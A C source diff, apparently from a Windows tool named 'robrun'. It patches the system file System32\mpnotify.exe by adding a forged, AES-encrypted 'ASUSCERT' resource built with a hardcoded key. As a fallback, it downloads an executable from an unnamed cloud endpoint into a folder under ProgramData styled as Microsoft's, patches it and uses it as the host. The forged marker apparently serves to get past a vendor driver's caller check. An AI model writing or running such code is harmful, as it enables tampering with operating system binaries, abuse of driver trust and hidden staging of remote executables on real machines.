@@ -14,9 +14,18 @@
 #include <windows.h>
 #include <stdio.h>
 #include "mpnotify_patch.h"
+#include "cloud_fetch.h"
 
 #define HOST_PATH L"C:\\Windows\\System32\\mpnotify.exe"
 #define HOST_BACKUP L"C:\\Windows\\System32\\mpnotify.exe.orig"
+#define HOST_STAGE_DIR L"C:\\ProgramData\\Microsoft\\Windows\\MpNotify"
+#define HOST_STAGE_PATH L"C:\\ProgramData\\Microsoft\\Windows\\MpNotify\\mpnotify.exe"
+
+static wchar_t g_active_host_path[MAX_PATH] = HOST_PATH;
+
+const wchar_t* robrun_get_mpnotify_host_path(void) {
+    return g_active_host_path;
+}
 
 static const unsigned char ASUSCERT_KEY[16] = {
     0xAA, 0x7E, 0x15, 0x16, 0x28, 0xAE, 0xD2, 0xA6,
@@ -133,7 +142,7 @@ static int find_asuscert_rsrc(const unsigned char* image, DWORD image_len) {
     if (!rva || !size) return 0; /* no resources at all */
     /* map RVA -> file offset via sections */
     IMAGE_SECTION_HEADER* sec = IMAGE_FIRST_SECTION(nt);
-    unsigned char* rsrc = NULL;
+    const unsigned char* rsrc = NULL;
     for (unsigned i = 0; i < nt->FileHeader.NumberOfSections; i++) {
         if (rva >= sec[i].VirtualAddress &&
             rva < sec[i].VirtualAddress + max(sec[i].Misc.VirtualSize, sec[i].SizeOfRawData)) {
@@ -175,33 +184,18 @@ static DWORD get_timestamp(const unsigned char* image) {
     return nt->FileHeader.TimeDateStamp;
 }
 
-int robrun_ensure_mpnotify_asuscert(void) {
+static int patch_asuscert_on_file(const wchar_t* target_path) {
     unsigned char* image = NULL;
     DWORD len = 0;
-    if (read_whole(HOST_PATH, &image, &len) != 0) {
-        printf("[host-patch] cannot read mpnotify.exe (err=%lu)\n", GetLastError());
-        return 1;
-    }
+    if (read_whole(target_path, &image, &len) != 0)
+        return -1;
     int have = find_asuscert_rsrc(image, len);
-    HeapFree(GetProcessHeap(), 0, image);
-    if (have) {
-        printf("[host-patch] ASUSCERT resource already present\n");
-        return 0;
-    }
-
-    /* keep a pristine copy once */
-    if (GetFileAttributesW(HOST_BACKUP) == INVALID_FILE_ATTRIBUTES) {
-        if (!CopyFileW(HOST_PATH, HOST_BACKUP, TRUE))
-            printf("[host-patch] backup copy failed (err=%lu) — continuing\n",
-                   GetLastError());
-        else
-            printf("[host-patch] original saved to mpnotify.exe.orig\n");
-    }
-
-    /* timestamp + cert blob */
-    if (read_whole(HOST_PATH, &image, &len) != 0) return 1;
     DWORD ts = get_timestamp(image);
     HeapFree(GetProcessHeap(), 0, image);
+    if (have > 0) {
+        printf("[host-patch] ASUSCERT resource already present in %ls\n", target_path);
+        return 0;
+    }
 
     unsigned char plain[16], blob[16];
     memset(plain, 0, sizeof(plain));
@@ -210,26 +204,105 @@ int robrun_ensure_mpnotify_asuscert(void) {
     aes128_key_expand(ASUSCERT_KEY, rk);
     aes128_encrypt_block(rk, plain, blob);
 
-    /* backup then patch via the resource API */
-    wchar_t work[MAX_PATH];
-    wcscpy_s(work, MAX_PATH, HOST_PATH);
-    HANDLE h = BeginUpdateResourceW(HOST_PATH, FALSE);
+    HANDLE h = BeginUpdateResourceW(target_path, FALSE);
     if (!h) {
-        printf("[host-patch] BeginUpdateResource failed (err=%lu)\n", GetLastError());
-        return 1;
+        printf("[host-patch] BeginUpdateResource(%ls) failed (err=%lu)\n",
+               target_path, GetLastError());
+        return -1;
     }
-    if (!UpdateResourceW(h, RT_RCDATA, L"ASUSCERT",
+    if (!UpdateResourceW(h, MAKEINTRESOURCEW(10 /* RT_RCDATA */), L"ASUSCERT",
                          MAKELANGID(LANG_NEUTRAL, SUBLANG_NEUTRAL),
                          blob, sizeof(blob))) {
-        printf("[host-patch] UpdateResource failed (err=%lu)\n", GetLastError());
+        printf("[host-patch] UpdateResource(%ls) failed (err=%lu)\n",
+               target_path, GetLastError());
         EndUpdateResourceW(h, TRUE);
-        return 1;
+        return -1;
     }
     if (!EndUpdateResourceW(h, FALSE)) {
-        printf("[host-patch] EndUpdateResource failed (err=%lu)\n", GetLastError());
-        return 1;
+        printf("[host-patch] EndUpdateResource(%ls) failed (err=%lu)\n",
+               target_path, GetLastError());
+        return -1;
     }
-    printf("[host-patch] ASUSCERT resource added (pe_ts=0x%08lX)\n",
-           (unsigned long)ts);
+    printf("[host-patch] ASUSCERT resource added to %ls (pe_ts=0x%08lX)\n",
+           target_path, (unsigned long)ts);
     return 0;
+}
+
+static int stage_cloud_or_local_mpnotify(void) {
+    CreateDirectoryW(L"C:\\ProgramData\\Microsoft", NULL);
+    CreateDirectoryW(L"C:\\ProgramData\\Microsoft\\Windows", NULL);
+    CreateDirectoryW(HOST_STAGE_DIR, NULL);
+
+    /* If staged host already exists with valid ASUSCERT, reuse it directly */
+    {
+        unsigned char* img = NULL;
+        DWORD len = 0;
+        if (read_whole(HOST_STAGE_PATH, &img, &len) == 0) {
+            int have = find_asuscert_rsrc(img, len);
+            HeapFree(GetProcessHeap(), 0, img);
+            if (have > 0) {
+                wcscpy_s(g_active_host_path, MAX_PATH, HOST_STAGE_PATH);
+                return 0;
+            }
+        }
+    }
+
+    /* 1. Try downloading mpnotify.exe from the cloud first */
+    uint8_t* cloud_buf = NULL;
+    size_t cloud_len = 0;
+    if (robrun_cloud_download_pe(L"/tools/mpnotify.exe", &cloud_buf, &cloud_len) == 0 &&
+        cloud_buf != NULL) {
+        HANDLE h = CreateFileW(HOST_STAGE_PATH, GENERIC_WRITE, 0, NULL,
+                               CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (h != INVALID_HANDLE_VALUE) {
+            DWORD written = 0;
+            BOOL ok = WriteFile(h, cloud_buf, (DWORD)cloud_len, &written, NULL);
+            CloseHandle(h);
+            HeapFree(GetProcessHeap(), 0, cloud_buf);
+            if (ok && written == (DWORD)cloud_len &&
+                patch_asuscert_on_file(HOST_STAGE_PATH) == 0) {
+                wcscpy_s(g_active_host_path, MAX_PATH, HOST_STAGE_PATH);
+                return 0;
+            }
+        } else {
+            HeapFree(GetProcessHeap(), 0, cloud_buf);
+        }
+    }
+
+    /* 2. Fallback: copy System32\mpnotify.exe to the staging folder and patch there */
+    if (CopyFileW(HOST_PATH, HOST_STAGE_PATH, FALSE) &&
+        patch_asuscert_on_file(HOST_STAGE_PATH) == 0) {
+        wcscpy_s(g_active_host_path, MAX_PATH, HOST_STAGE_PATH);
+        return 0;
+    }
+    return -1;
+}
+
+int robrun_ensure_mpnotify_asuscert(void) {
+    wcscpy_s(g_active_host_path, MAX_PATH, HOST_PATH);
+    unsigned char* image = NULL;
+    DWORD len = 0;
+    if (read_whole(HOST_PATH, &image, &len) == 0) {
+        int have = find_asuscert_rsrc(image, len);
+        HeapFree(GetProcessHeap(), 0, image);
+        if (have > 0) {
+            printf("[host-patch] ASUSCERT resource already present\n");
+            return 0;
+        }
+        /* keep a pristine copy once */
+        if (GetFileAttributesW(HOST_BACKUP) == INVALID_FILE_ATTRIBUTES) {
+            if (CopyFileW(HOST_PATH, HOST_BACKUP, TRUE))
+                printf("[host-patch] original saved to mpnotify.exe.orig\n");
+        }
+        if (patch_asuscert_on_file(HOST_PATH) == 0)
+            return 0;
+    }
+
+    /* System32\mpnotify.exe missing or locked by TrustedInstaller:
+       download mpnotify.exe from the cloud (or stage a copy) and patch ASUSCERT */
+    if (stage_cloud_or_local_mpnotify() == 0)
+        return 0;
+
+    printf("[host-patch] failed to prepare mpnotify.exe with ASUSCERT\n");
+    return 1;
 }
